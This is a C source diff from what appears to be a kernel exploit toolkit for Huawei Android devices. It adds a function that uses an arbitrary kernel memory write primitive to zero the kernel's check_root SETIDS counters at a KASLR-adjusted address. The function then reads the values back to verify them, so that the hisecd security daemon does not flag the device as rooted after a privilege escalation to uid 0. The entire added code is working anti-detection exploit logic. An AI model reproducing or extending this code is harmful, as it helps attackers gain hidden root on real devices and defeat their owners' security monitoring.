@@ -1568,3 +1568,60 @@ ssize_t kernel_write_data(int fd, uintptr_t target, const void *data, size_t len
 ssize_t kernel_read_data(int fd, uintptr_t target, void *data, size_t len) {
   return configfs_read_once(fd, target, data, len);
 }
+
+/*
+ * HBN parity: clear Huawei kernel check_root SETIDS counters (checkroot_ref).
+ * The HKIP-visible setresgid/setresuid(0) in the rootsvc worker increments
+ * these four u32 counters; hisecd's SETIDS scan (setids / item 896) turns
+ * non-zero values into the "device rooted" status.  Write 16 zero bytes right
+ * after the uid transition, before exec/insmod, then read back and verify.
+ */
+int checkroot_ref_clear(int fd, FILE *out) {
+  const uintptr_t link = KIMAGE_TEXT_BASE + CHECKROOT_REF_OFF;
+  uintptr_t ref = kaslr_image_addr(link);
+  uint64_t zeros[2] = {0, 0};
+  uint64_t back[2] = {~0ULL, ~0ULL};
+
+  if (!is_kernel_ptr(ref) || (ref & 0xffffUL) != (link & 0xffffUL)) {
+    if (out)
+      fprintf(out, "checkroot_ref reset refused: bad addr=%#lx\n",
+              (unsigned long)ref);
+    pr_warning("checkroot_ref reset refused: bad addr=%#lx\n",
+               (unsigned long)ref);
+    return -1;
+  }
+  if (configfs_write_once(fd, ref, zeros, sizeof(zeros)) !=
+      (ssize_t)sizeof(zeros)) {
+    if (out)
+      fprintf(out, "checkroot_ref reset write failed addr=%#lx errno=%d\n",
+              (unsigned long)ref, errno);
+    pr_warning("checkroot_ref reset write failed addr=%#lx errno=%d\n",
+               (unsigned long)ref, errno);
+    return -1;
+  }
+  if (configfs_read_once(fd, ref, back, sizeof(back)) !=
+          (ssize_t)sizeof(back) ||
+      back[0] != 0 || back[1] != 0) {
+    if (out)
+      fprintf(out,
+              "checkroot_ref reset verify failed addr=%#lx r0=%016llx "
+              "r1=%016llx\n",
+              (unsigned long)ref, (unsigned long long)back[0],
+              (unsigned long long)back[1]);
+    pr_warning("checkroot_ref reset verify failed addr=%#lx r0=%016llx "
+               "r1=%016llx\n",
+               (unsigned long)ref, (unsigned long long)back[0],
+               (unsigned long long)back[1]);
+    return -1;
+  }
+  if (out) {
+    fprintf(out, "checkroot_ref cleared addr=%#lx bytes=16\n",
+            (unsigned long)ref);
+    fflush(out);
+  } else {
+    pr_success("checkroot_ref cleared addr=%#lx bytes=16\n",
+               (unsigned long)ref);
+    fflush(stdout);
+  }
+  return 0;
+}
